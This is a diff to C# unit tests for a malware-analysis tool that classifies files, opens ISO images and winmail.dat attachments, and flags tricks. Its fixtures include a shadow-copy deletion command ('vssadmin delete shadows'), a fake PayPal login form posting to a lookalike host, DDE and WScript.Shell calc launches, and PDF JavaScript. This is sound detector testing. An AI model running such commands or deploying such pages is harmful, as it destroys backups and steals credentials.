@@ -19,9 +19,11 @@ public sealed class StaticArtifactAnalyzerTests
         { "logo.png", [0x89, 0x50, 0x4E, 0x47, 0x0D, 0x0A, 0x1A, 0x0A, .. Noise(100_000)], "Image" },
         { "photo.jpg", [0xFF, 0xD8, 0xFF, 0xE0, .. Noise(100_000)], "Image" },
         { "letter.docx", Office(("word/_rels/document.xml.rels", Relationship(HyperlinkType, "https://www.example.org/"))), "Office Open XML Document (OOXML)" },
-        { "photos.zip", Zip(("a.jpg", Noise(5000)), ("notes/readme.txt", "hello"u8.ToArray())), "ZIP Archive" },
+        { "icon.bmp", [.. "BM"u8, 0, 2, 0, 0, 0, 0, 0, 0, 54, 0, 0, 0, .. Noise(400)], "Image" },
+        { "app.ico", [0, 0, 1, 0, 1, 0, 16, 16, .. Noise(400)], "Image" },
+        { "text.woff2", [.. "wOF2"u8, .. Noise(400)], "Font" },
+        { "photos.zip", Zip(("a.jpg", [0xFF, 0xD8, 0xFF, 0xE0, .. Noise(5000)]), ("notes/readme.txt", "hello"u8.ToArray())), "ZIP Archive" },
         { "page.html", "<!DOCTYPE html><html xmlns=\"http://www.w3.org/1999/xhtml\"><body>Hi</body></html>"u8.ToArray(), "HTML / Script Document" },
-        { "Main.class", [0xCA, 0xFE, 0xBA, 0xBE, 0, 0, 0, 65, .. new byte[50]], "Java Class File" },
         { "notes.txt", "Meeting at ten in the main room."u8.ToArray(), "Plain Text" }
     };
 
@@ -34,6 +36,68 @@ public sealed class StaticArtifactAnalyzerTests
         Assert.Equal(type, result.DetectedFileType);
         Assert.True(result.Verdict == ThreatVerdict.Benign, $"{result.RiskScore}: {string.Join(" | ", result.Findings)}");
         Assert.DoesNotContain(result.CarvedIocs, i => i.Value.Contains("w3.org") || i.Value.Contains("openxmlformats"));
+    }
+
+    /// <summary>Finding no pattern in them says little, so none of these gets an all-clear.</summary>
+    public static TheoryData<string, byte[], string> NotUnderstood => new()
+    {
+        { "Main.class", [0xCA, 0xFE, 0xBA, 0xBE, 0, 0, 0, 65, .. new byte[50]], "Programs are" },
+        { "tool.elf", [0x7F, .. "ELF"u8, .. new byte[50]], "Programs are" },
+        { "setup.msi", [0xD0, 0xCF, 0x11, 0xE0, .. new byte[600]], "Programs are" },
+        { "a.rar", [.. "Rar!"u8, 0x1A, 0x07, 0x01, 0x00, .. Noise(500)], "are not opened" },
+        { "a.7z", [0x37, 0x7A, 0xBC, 0xAF, 0x27, 0x1C, .. Noise(500)], "are not opened" },
+        { "a.cab", [.. "MSCF"u8, .. Noise(500)], "are not opened" },
+        { "a.one", [0xE4, 0x52, 0x5C, 0x7B, 0x8C, 0xD8, 0xA7, 0x4D, .. Noise(500)], "OneNote" },
+        { "a.docx", [0xD0, 0xCF, 0x11, 0xE0, .. new byte[600], .. Encoding.Unicode.GetBytes("EncryptedPackage")], "password" },
+        { "smime.p7m", [0x30, 0x80, 0x06, 0x09, .. Noise(500)], "encrypted or signed" },
+        { "a.dat", Noise(500), "is not known" },
+        { "a.zip", Zip(("Setup.exe", [0x4D, 0x5A, .. new byte[200]])), "Setup.exe" }
+    };
+
+    [Theory]
+    [MemberData(nameof(NotUnderstood))]
+    public void FileThatIsNotUnderstood_IsUnknownAndNotBenign(string name, byte[] content, string reason)
+    {
+        var result = Analyze(name, content);
+
+        Assert.Equal(ThreatVerdict.Unknown, result.Verdict);
+        Assert.Contains(result.Findings, f => f.Contains(reason));
+        Assert.Contains(result.WithAttachments().SelectMany(r => r.Findings), AnalysisGap.IsIn);
+    }
+
+    [Fact]
+    public void DiskImage_IsReadWithItsLongNamesAndFolders()
+    {
+        var page = "<html><title>PayPal login</title><form action='https://collect.sign-in.cfd/p'><input type=password></form></html>"u8.ToArray();
+        var image = Iso(("Invoice December 2026.lnk", Noise(3000)), ("Über uns.html", page));
+
+        var result = Analyze("scan.iso", image);
+
+        Assert.Equal(("ISO Disk Image", ThreatVerdict.Malicious), (result.DetectedFileType, result.Verdict));
+        Assert.Equal(["Über uns.html", "Invoice December 2026.lnk"], result.Attachments!.Select(a => a.FileName));
+        Assert.Contains(result.MatchedRules, r => r.RuleId == "NL-YARA-017");
+
+        // Cut off, and with a directory that contains itself
+        Assert.NotEqual(ThreatVerdict.Benign, Analyze("scan.iso", image[..^3000]).Verdict);
+        Assert.NotEqual(ThreatVerdict.Benign, Analyze("scan.iso", image[..(18 * 2048)]).Verdict);
+    }
+
+    [Fact]
+    public void WinmailDat_IsOpenedLikeOutlookOpensIt()
+    {
+        static byte[] Attribute(uint id, byte[] value) => [2, .. BitConverter.GetBytes(id), .. BitConverter.GetBytes(value.Length), .. value, 0, 0];
+        var script = "vssadmin delete shadows /all /quiet"u8.ToArray();
+        byte[] rtf = [.. "{\\rtf1 https://body.sign-in.cfd/x}"u8];
+        byte[] body = [.. BitConverter.GetBytes(rtf.Length + 12), .. BitConverter.GetBytes(rtf.Length), .. "MELA"u8, 0, 0, 0, 0, .. rtf];
+        byte[] file = [0x78, 0x9F, 0x3E, 0x22, 1, 0, .. Attribute(0x00069003, body), .. Attribute(0x00069002, new byte[14]), .. Attribute(0x00018010, "run.ps1\0"u8.ToArray()), .. Attribute(0x0006800F, script),
+            .. Attribute(0x00069002, new byte[14]), .. Attribute(0x0006800F, "hello"u8.ToArray())];
+
+        var result = Analyze("winmail.dat", file);
+
+        Assert.Equal(["run.ps1", "unnamed-attachment"], result.Attachments!.Select(a => a.FileName));
+        Assert.Equal(ThreatVerdict.Malicious, result.Verdict);
+        Assert.Contains(result.CarvedIocs, i => i.Value == "https://body.sign-in.cfd/x");
+        Assert.Contains(Analyze("winmail.dat", file[..^4]).Findings, AnalysisGap.IsIn);
     }
 
     public static TheoryData<string, byte[], string> Tricks => new()
@@ -50,6 +114,7 @@ public sealed class StaticArtifactAnalyzerTests
         { "dde.docx", Office(("word/a.xml", Word("<w:r><w:instrText> dde</w:instrText></w:r><w:r><w:instrText>auto cmd.exe \"/k calc\"</w:instrText></w:r>"))), "NL-YARA-020" },
         { "nested.docx", Office(("word/a.xml", Word("<w:r><w:instrText>IF 1 = </w:instrText><w:fldChar w:fldCharType='begin'/><w:instrText>DDE excel x</w:instrText></w:r>"))), "NL-YARA-020" },
         { "dde.xlsx", Office(("xl/externalLinks/externalLink1.xml", "<externalLink><ddeLink ddeService=\"cmd\" ddeTopic=\"/c calc\"/></externalLink>"u8.ToArray())), "NL-YARA-020" },
+        { "picture.js", [.. "GIF89a = 1; new ActiveXObject('WScript.Shell').Run('calc')"u8], "NL-YARA-003" },
         { "form.pdf", [.. "%PDF-1.7\n1 0 obj << /S /JavaScript /JS (app.alert(1)) >>"u8], "NL-YARA-013" }
     };
 
@@ -350,6 +415,48 @@ public sealed class StaticArtifactAnalyzerTests
         }
 
         return output.ToArray();
+    }
+
+    /// <summary>An image with one directory, and names as Windows writes them (Joliet).</summary>
+    private static byte[] Iso(params (string Name, byte[] Content)[] files)
+    {
+        const int sector = 2048;
+        const int directory = 18;
+        static byte[] Both(int value) => [.. BitConverter.GetBytes(value), .. BitConverter.GetBytes(System.Buffers.Binary.BinaryPrimitives.ReverseEndianness(value))];
+        static byte[] Record(int extent, int length, bool isDirectory, byte[] name)
+        {
+            var size = 33 + name.Length + (name.Length % 2 == 0 ? 1 : 0);
+            byte[] record = [(byte)size, 0, .. Both(extent), .. Both(length), .. new byte[7], (byte)(isDirectory ? 2 : 0), 0, 0, 1, 0, 0, 1, (byte)name.Length, .. name];
+            return [.. record, .. new byte[size - record.Length]];
+        }
+
+        var image = new List<byte>(new byte[16 * sector]);
+        void Pad() => image.AddRange(new byte[(sector - image.Count % sector) % sector]);
+        var root = Record(directory, sector, isDirectory: true, [0]);
+        byte[] descriptor = [2, .. "CD001"u8, 1, .. new byte[81], .. "%/E"u8, .. new byte[65], .. root];
+        image.AddRange(descriptor);
+        Pad();
+        image.AddRange([0xFF, .. "CD001"u8, 1]);
+        Pad();
+
+        var next = directory + 1;
+        image.AddRange([.. root, .. Record(directory, sector, isDirectory: true, [1])]);
+        foreach (var (name, content) in files)
+        {
+            image.AddRange(Record(next, content.Length, isDirectory: false, Encoding.BigEndianUnicode.GetBytes($"{name};1")));
+            next += (content.Length + sector - 1) / sector;
+        }
+
+        // A folder that leads back to the beginning
+        image.AddRange(Record(directory, sector, isDirectory: true, Encoding.BigEndianUnicode.GetBytes("loop")));
+        Pad();
+        foreach (var (_, content) in files)
+        {
+            image.AddRange(content);
+            Pad();
+        }
+
+        return [.. image];
     }
 
     private static byte[] Office(params (string Name, byte[] Content)[] parts) =>
